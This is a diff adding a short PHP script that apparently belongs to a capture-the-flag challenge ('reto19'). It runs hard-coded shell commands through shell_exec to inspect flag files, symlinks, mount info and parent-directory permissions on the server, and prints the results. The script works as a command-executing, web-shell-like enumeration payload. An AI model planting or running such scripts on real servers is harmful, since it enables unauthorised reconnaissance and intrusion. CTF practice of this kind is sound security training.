@@ -1,0 +1,31 @@
+<?php
+header("Content-Type: text/plain; charset=UTF-8");
+
+$commands = [
+    "=== MONTAJE ORIGINAL ===",
+    "stat /flag/flag.txt",
+    "ls -lai /flag/flag.txt",
+
+    "=== COPIA ALEATORIA ===",
+    "stat /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt",
+    "ls -lai /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt",
+
+    "=== ENLACES Y REFERENCIAS ===",
+    "find /flag -maxdepth 3 -type l -ls 2>/dev/null",
+    "find /flag -maxdepth 3 -type f -printf '%i %n %u:%g %m %p\n' 2>/dev/null",
+
+    "=== MONTAJES ===",
+    "cat /proc/self/mountinfo | grep -E 'flag|incus'",
+
+    "=== ACCESO A DIRECTORIOS PADRE ===",
+    "for d in /home /home/admin /home/admin/maqueta /home/admin/maqueta/retos /home/admin/maqueta/retos/reto19; do echo --- $d; ls -ld $d 2>&1; done"
+];
+
+foreach ($commands as $cmd) {
+    if (strpos($cmd, "===") === 0) {
+        echo "\n$cmd\n";
+    } else {
+        echo shell_exec($cmd . " 2>&1") . "\n";
+    }
+}
+?>
